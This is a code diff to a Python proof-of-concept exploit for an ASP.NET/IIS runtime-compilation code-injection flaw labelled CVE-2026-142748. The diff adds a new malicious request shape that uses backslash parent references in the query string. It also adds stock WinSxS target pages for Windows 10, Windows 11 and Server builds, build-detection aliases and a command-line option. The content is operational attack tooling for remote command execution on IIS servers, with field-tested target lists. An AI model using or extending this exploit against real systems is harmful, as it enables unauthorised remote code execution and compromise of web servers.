@@ -1,5 +1,5 @@
 #!/usr/bin/env python3
-"""CVE-2026-142748 ("NemesIIS"): ASP.NET runtime-compilation code injection, proof of concept.
+r"""CVE-2026-142748 ("NemesIIS"): ASP.NET runtime-compilation code injection, proof of concept.
 
 For systems you are authorised to test.
 
@@ -13,8 +13,12 @@ How it works (details in analysis.md):
   * The first path segment (the "alias") ends the #ExternalSource("...") directive that ASP.NET writes
     into generated VB and continues with source text. It leaves __BuildControlTree and adds a field
     initializer, so the code runs when the handler factory creates the page.
-  * A cookieless session token followed by "/.." right before "?" makes IIS take part of the query
-    string as path. ASP.NET validates Request.Path (reduced to /zz) and compiles Request.FilePath.
+  * A cookieless session token plus "/.." right before "?" makes IIS take part of the query string as
+    path (stale query pointer). ASP.NET validates Request.Path and compiles Request.FilePath.
+    Default request shape ("query", as in the discoverers' write-up): the moved query text is "\..\.."
+    parent references that reduce Request.Path to the application root; backslashes are not URL segments
+    to IIS, so deep targets fit. Secondary shape ("--shape path", this analysis's original): "x/../../zz"
+    dot segments reduce Request.Path to /zz; it costs about twice the URL segments.
   * "..." segments walk from the application directory to the drive root (legacy path handling), so the
     compiled file can be any file on the application's volume that compiles as VB. On Windows Server
     the stock targets are compressed component-store copies of framework pages under WinSxS.
@@ -31,7 +35,8 @@ Limits: the target file's first pragma site must be inside a Sub (true for the s
 pages without server controls or script blocks); the application must use legacy path handling (no
 httpRuntime targetFramework >= 4.6.2); the target must be on the application's volume; commands must be
 ASCII and non-interactive; the application directory plus the target path must fit the 32-segment URL
-limit of IIS (stock WinSxS targets: application directory at most 8 levels below the drive root).
+limit of IIS (stock WinSxS targets: application directory up to 11 levels below the drive root with the
+default query shape and 12 "..." segments, more with --up; 8 levels with --shape path).
 """
 from __future__ import annotations
 
@@ -101,25 +106,29 @@ def _t(build: int, rel: str, origin: str, evidence: str) -> StockTarget:
 # OS-base components (tsportalwebpart, clientdeployment, PSWA resources) are stable; netfx4-* directories
 # follow whichever .NET update a host got, so they are listed after them. Formats seen: DCS\x01 (2016, 2022)
 # and DCN\x01 (2012 R2); both read as a directive-less VB page. 12-byte DCH\x01 stubs left by servicing
-# are not listed. Builds 19041 (Windows 10) and 26100 client (Windows 11) hold no usable store page.
+# are not listed. Windows 10/11 hold compressed copies on some hosts only; where they do not, use an
+# application page or a precompilation marker file (tools/site_enum.py) with --target / --targets-file.
 # Per-build order is by evidence. For any other host: tools/sxs_enum.py + sxs_verify.py + build_targets_db.py
 # and --targets-db, or --target / --targets-file.
 STOCK_TARGETS: Tuple[StockTarget, ...] = (
     # Windows Server 2022 (20348): 6 hosts scanned
     _t(20348, "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/error.aspx", WEBADMIN, "exec; seen 6/6"),
     _t(20348, "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx", WEBADMIN, "seen 6/6"),
+    _t(20348, "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/error.aspx", WEBADMIN + " (x86)", "seen 20/20 org-wide"),
     _t(20348, "amd64_tsportalwebfeed_31bf3856ad364e35_10.0.20348.5866_none_df1da25020777741/WebFeed.aspx", RDWEB + " (plain comment-only page)", "seen 6/6"),
     _t(20348, "amd64_tsportalwebfeed_31bf3856ad364e35_10.0.20348.2849_none_df1b57b220799a01/WebFeed.aspx", RDWEB + " (plain comment-only page)", "seen 6/6"),
     _t(20348, "amd64_tsportalwebpart_31bf3856ad364e35_10.0.20348.1_none_be04efa9b8a1c1d2/Default.aspx", RDWEB, "exec (lab .405); seen 0/6, removed by servicing"),
     # Windows Server 2016 (14393): 4 hosts scanned
-    _t(14393, "amd64_tsportalwebpart_31bf3856ad364e35_10.0.14393.4169_none_aa5808974a2aac6c/Default.aspx", RDWEB, "exec (XTK-FS16, 2026-12-09); seen 4/4"),
-    _t(14393, "amd64_clientdeployment-connectsite_31bf3856ad364e35_10.0.14393.0_none_d2443e4100c72a7c/Default.aspx", ESSENTIALS, "exec (XTK-FS16, 2026-12-09); seen 4/4"),
-    _t(14393, "amd64_tsportalwebfeed_31bf3856ad364e35_10.0.14393.4046_none_aca4a72b48a4220f/WebFeed.aspx", RDWEB + " (plain comment-only page)", "exec (XTK-FS16, 2026-12-09); seen 4/4"),
+    _t(14393, "amd64_tsportalwebpart_31bf3856ad364e35_10.0.14393.4169_none_aa5808974a2aac6c/Default.aspx", RDWEB, "exec (field-tested 2026-12-09); seen 4/4"),
+    _t(14393, "amd64_clientdeployment-connectsite_31bf3856ad364e35_10.0.14393.0_none_d2443e4100c72a7c/Default.aspx", ESSENTIALS, "exec (field-tested 2026-12-09); seen 4/4"),
+    _t(14393, "amd64_tsportalwebfeed_31bf3856ad364e35_10.0.14393.4046_none_aca4a72b48a4220f/WebFeed.aspx", RDWEB + " (plain comment-only page)", "exec (field-tested 2026-12-09); seen 4/4"),
     _t(14393, "amd64_tsportalwebfeed_31bf3856ad364e35_10.0.14393.0_none_644de88504cde0e5/WebFeed.aspx", RDWEB + " (plain comment-only page)", "seen 4/4"),
-    _t(14393, "msil_microsoft-windows-p..ccess-web.resources_31bf3856ad364e35_10.0.14393.0_en-us_67a5643b8f3f85d7/logon.aspx", PSWA, "exec (XTK-FS16, 2026-12-09); seen 4/4"),
+    _t(14393, "msil_microsoft-windows-p..ccess-web.resources_31bf3856ad364e35_10.0.14393.0_en-us_67a5643b8f3f85d7/logon.aspx", PSWA, "exec (field-tested 2026-12-09); seen 4/4"),
     _t(14393, "amd64_tsportalwebpart_31bf3856ad364e35_10.0.14393.0_none_620a5da1064dcfc0/Default.aspx", RDWEB, "seen 3/4 (name computed earlier, now observed)"),
     _t(14393, "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15552.17062_none_145a37d52c8d6cc5/error.aspx", WEBADMIN + ", .NET 4.8", "seen 2/4"),
+    _t(14393, "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15552.17062_none_5c076eac410995cb/error.aspx", WEBADMIN + ", .NET 4.8 (x86)", "seen 2/4"),
     _t(14393, "amd64_netfx-aspnet_webadmin_b03f5f7f11d50a3a_10.0.14393.0_none_4f2e7db4d0385808/error.aspx", WEBADMIN + ", .NET 2.0/3.5", "seen 2/4"),
+    _t(14393, "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.161_none_e43af07bbe6f8f08/error.aspx", WEBADMIN + ", .NET 4.8 update (x86)", "seen 1/4"),
     _t(14393, "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_b50de10ff887351c/error.aspx", WEBADMIN + ", in-box 4.6.2", "seen 1/4 (stub on 3)"),
     # Windows Server 2012 R2 (9600): 5 hosts scanned
     _t(9600, "amd64_tsportalwebpart_31bf3856ad364e35_6.3.9600.16384_none_25545230c39231cd/Default.aspx", RDWEB, "seen 5/5"),
@@ -130,19 +139,36 @@ STOCK_TARGETS: Tuple[StockTarget, ...] = (
     _t(9600, "msil_microsoft-windows-p..ccess-web.resources_31bf3856ad364e35_6.3.9600.16384_en-us_2aef58cb4c83e7e4/logon.aspx", PSWA, "seen 5/5"),
     _t(9600, "amd64_netfx-aspnet_webadmin_b03f5f7f11d50a3a_6.3.9600.16384_none_b33ab571f4144d23/error.aspx", WEBADMIN + ", .NET 2.0/3.5", "seen 3/5"),
     _t(9600, "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9680.16462_none_d9ea727b938d4397/error.aspx", WEBADMIN + ", .NET 4.x", "seen 3/5 (stub on 1)"),
+    _t(9600, "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9680.16462_none_2197a952a8096c9d/error.aspx", WEBADMIN + ", .NET 4.x (x86)", "seen 3/5"),
     _t(9600, "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9696.16561_none_daf8cb919299ee7a/error.aspx", WEBADMIN + ", .NET 4.x", "seen 1/5"),
+    _t(9600, "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9632.17020_none_17cb7076b6ef78c3/error.aspx", WEBADMIN + ", .NET 4.x (x86)", "seen 1/5"),
+    # Windows 11 24H2/25H2 (26100/26200, also Server 2025 per the write-up): .NET 4.8.1 store copies are
+    # compressed on some hosts and plain on others (org scan: 16-22/116 on 26100, 39/54 on 26200; none on the
+    # one client with ASP.NET enabled). x86 default.aspx is the discoverers' published target.
+    _t(26200, "x86_" + "netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b/default.aspx", WEBADMIN + ", .NET 4.8.1 (x86)", "exec (write-up); seen 39/54"),
+    _t(26200, "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_9e7d724a3f25ca75/error.aspx", WEBADMIN + ", .NET 4.8.1", "seen 39/54"),
+    _t(26200, "amd64_netfx-aspnet_webadmin_b03f5f7f11d50a3a_10.0.26100.1_none_3c6d2502e391e75a/error.aspx", WEBADMIN + ", .NET 3.5", "seen 2/54"),
+    _t(26100, "amd64_netfx-aspnet_webadmin_b03f5f7f11d50a3a_10.0.26100.1_none_3c6d2502e391e75a/error.aspx", WEBADMIN + ", .NET 3.5", "seen 22/116"),
+    _t(26100, "x86_netfx-aspnet_webadmin_b03f5f7f11d50a3a_10.0.26100.1_none_841a5bd9f80e1060/error.aspx", WEBADMIN + ", .NET 3.5 (x86)", "seen 22/116"),
+    _t(26100, "x86_" + "netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b/default.aspx", WEBADMIN + ", .NET 4.8.1 (x86)", "exec (write-up); seen 16/116"),
+    _t(26100, "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_9e7d724a3f25ca75/error.aspx", WEBADMIN + ", .NET 4.8.1", "seen 16/116"),
+    # Windows 10 20H2-22H2 (19042-19045): .NET 4.8 store copies, compressed on some hosts (2 of 5)
+    _t(19045, "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15805.0_none_a7c09bda03ee02b8/error.aspx", WEBADMIN + ", .NET 4.8", "seen 2/5 (19043-19045)"),
+    _t(19045, "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15805.0_none_ef6dd2b1186a2bbe/error.aspx", WEBADMIN + ", .NET 4.8 (x86)", "seen 2/5 (19043-19045)"),
     # Not observed on any host: names computed for the build's base component version
     _t(17763, "amd64_tsportalwebpart_31bf3856ad364e35_10.0.17763.1_none_255bdc0b47c49755/Default.aspx", RDWEB, "computed"),
     _t(26100, "amd64_tsportalwebpart_31bf3856ad364e35_10.0.26100.1_none_31899a865827c5de/Default.aspx", RDWEB + " (Server 2025 only)", "computed"),
 )
 
 BUILD_ALIASES = {"2012r2": 9600, "2016": 14393, "2019": 17763, "2022": 20348, "2025": 26100,
-                 "win10": 19041, "win11": 26100}
-NO_STOCK_TARGET_BUILDS = {19041: "Windows 10", 22000: "Windows 11", 22621: "Windows 11"}
+                 "win10": 19045, "win11": 26200, "24h2": 26100, "25h2": 26200}
+# Windows 10 builds share one .NET 4.8 store component; 26300 previews carried only plain copies.
+BUILD_EQUIVALENT = {19041: 19045, 19042: 19045, 19043: 19045, 19044: 19045, 26300: 26200}
+NO_STOCK_TARGET_BUILDS = {22000: "Windows 11 21H2", 22621: "Windows 11 22H2", 22631: "Windows 11 23H2"}
 # Order to try builds in when the host's build is unknown (IIS/10.0 covers 2016 to 2025).
-DEFAULT_BUILD_ORDER = (20348, 14393, 17763, 26100, 9600)
+DEFAULT_BUILD_ORDER = (20348, 14393, 26200, 26100, 19045, 17763, 9600)
 # Server header -> builds that ship that IIS version.
-IIS_VERSION_BUILDS = {"8.5": (9600,), "8.0": (9200,), "10.0": (20348, 14393, 17763, 26100)}
+IIS_VERSION_BUILDS = {"8.5": (9600,), "8.0": (9200,), "10.0": DEFAULT_BUILD_ORDER[:-1]}
 
 
 def parse_build(text: str) -> int:
@@ -150,7 +176,8 @@ def parse_build(text: str) -> int:
     if key in BUILD_ALIASES:
         return BUILD_ALIASES[key]
     try:
-        return int(key)
+        number = int(key)
+        return BUILD_EQUIVALENT.get(number, number)
     except ValueError:
         raise PocError(f"unknown build {text!r}: give a number (9600, 14393, 17763, 20348, 26100) or "
                        f"one of {', '.join(BUILD_ALIASES)}") from None
@@ -263,7 +290,42 @@ def load_targets_file(path: str) -> List[str]:
     return [normalize_target(line) for line in lines if line]
 
 
-def build_request_target(base_path: str, alias: str, target: str, up_levels: Optional[int]) -> str:
+REQUEST_SHAPES = ("query", "path")   # first is the default
+
+
+def build_request_target(base_path: str, alias: str, target: str, up_levels: Optional[int],
+                         shape: str = REQUEST_SHAPES[0]) -> str:
+    if shape == "query":
+        return build_request_target_query(base_path, alias, target, up_levels)
+    return build_request_target_path(base_path, alias, target, up_levels)
+
+
+def build_request_target_query(base_path: str, alias: str, target: str, up_levels: Optional[int]) -> str:
+    r"""Request shape of the discoverers' write-up (Searchlight, 2026-12-09):
+
+    /(X(A))<base>/<alias>/...(/...)/<target>/<s x 3k>/..?\..(x k)?x
+
+    The stale query pointer moves the first 3k query characters (k backslash parent references) into the
+    path, so the path info is "/?\..\..": k = segments after the application root + 1 (the "?" segment),
+    which reduces Request.Path to the application root exactly (one more would leave the root and throw).
+    Backslashes are not URL segments to IIS, so only the S path segments plus "?" count against the
+    32-segment limit. The query must be longer than the "s" run or the worker process faults: "?x" pads it.
+    """
+    target_segments = [urllib.parse.quote(seg, safe="") for seg in target.split("/")]
+    base_count = len([seg for seg in base_path.split("/") if seg])
+    budget = MAX_URL_SEGMENTS - 2 - base_count - 1 - len(target_segments)   # "..." segments that still fit
+    if up_levels is None:
+        up_levels = min(MAX_UP_LEVELS, budget)
+    if up_levels < 1 or up_levels > budget:
+        raise PocError(f"{target!r} needs more URL segments than IIS accepts ({MAX_URL_SEGMENTS}): "
+                       f"room for {max(budget, 0)} '...' segments, asked for {max(up_levels, 1)}")
+    segments = [encode_alias(alias)] + ["..."] * up_levels + target_segments
+    k = len(segments) + 1
+    parents = "\\.." * k
+    return f"/(X(A)){base_path}{'/'.join(segments)}/{'s' * (3 * k)}/..?{parents}?x"
+
+
+def build_request_target_path(base_path: str, alias: str, target: str, up_levels: Optional[int]) -> str:
     """Build the request target (path and query) for one alias and one target file.
 
     <base>/<alias>/...(/...)/<target>/<s x n>/(S(x))/..?x/../(..)/zz&pad=PPP
@@ -420,16 +482,18 @@ STATUS_HINTS = {
 class Session:
     """One application URL plus the target file that worked."""
 
-    def __init__(self, transport: Transport, endpoint: Endpoint, up_levels: Optional[int]) -> None:
+    def __init__(self, transport: Transport, endpoint: Endpoint, up_levels: Optional[int],
+                 shape: str = REQUEST_SHAPES[0]) -> None:
         self._transport = transport
         self._endpoint = endpoint
         self._up_levels = up_levels
+        self._shape = shape
         self._last_failure = "no request sent"
         self.target: Optional[str] = None
 
     def _send(self, alias: str, target: str, headers: Optional[Dict[str, str]], action: str) -> Optional[str]:
         """Send one request. Return the text after the sentinel, or None when the code did not run."""
-        request_target = build_request_target(self._endpoint.base_path, alias, target, self._up_levels)
+        request_target = build_request_target(self._endpoint.base_path, alias, target, self._up_levels, self._shape)
         result = self._transport.get(request_target, headers)
         text = result.text
         ran = result.status == 200 and text.startswith(SENTINEL)
@@ -747,8 +811,8 @@ def parse_args(argv: Optional[Sequence[str]]) -> argparse.Namespace:
     parser.add_argument("--targets-file", metavar="FILE",
                         help="text file with one target path per line ('#' starts a comment); tried after any --target")
     parser.add_argument("-b", "--build", metavar="BUILD",
-                        help="Windows build of the target (9600, 14393, 17763, 20348, 26100 or 2012r2, 2016, 2019, "
-                             "2022, 2025): its stock targets are tried first. Default: guessed from the IIS Server "
+                        help="Windows build of the target (9600, 14393, 17763, 20348, 19045, 26100, 26200 or 2012r2, "
+                             "2016, 2019, 2022, 2025, win10, win11, 24h2, 25h2): its stock targets are tried first. Default: guessed from the IIS Server "
                              "header (8.5 = 2012 R2; 10.0 = 2016 to 2025)")
     parser.add_argument("--only-build", action="store_true",
                         help="with --build: do not fall back to stock targets of other builds")
@@ -758,6 +822,11 @@ def parse_args(argv: Optional[Sequence[str]]) -> argparse.Namespace:
                         help="with --targets-db: skip entries seen on fewer than this share of scanned hosts (0-1)")
     parser.add_argument("--include-stubs", action="store_true",
                         help="with --targets-db: also try 12-byte DCH store stubs (untested as targets)")
+    parser.add_argument("--shape", choices=REQUEST_SHAPES, default=REQUEST_SHAPES[0],
+                        help="request shape: 'query' (default; the discoverers' write-up: backslash parent "
+                             "references from the query reduce Request.Path to the application root, fewer "
+                             "URL segments) or 'path' (secondary; this analysis's original shape: dot "
+                             "segments reduce Request.Path to /zz, about twice the URL segments)")
     parser.add_argument("--up", type=int, default=None, metavar="N",
                         help="number of '...' segments: at least the depth of the application directory plus one, "
                              f"more is harmless (default: as many as the {MAX_URL_SEGMENTS}-segment URL limit of IIS "
@@ -790,7 +859,7 @@ def run(args: argparse.Namespace, color: bool) -> int:
         return EXIT_OK
     endpoint = Endpoint.parse(args.url)
     transport = Transport(endpoint, args.timeout, not args.insecure, args.proxy, args.user_agent)
-    session = Session(transport, endpoint, args.up)
+    session = Session(transport, endpoint, args.up, args.shape)
     candidates: List[str] = [normalize_target(t) for t in (args.target or [])]
     if args.targets_file:
         candidates += load_targets_file(args.targets_file)
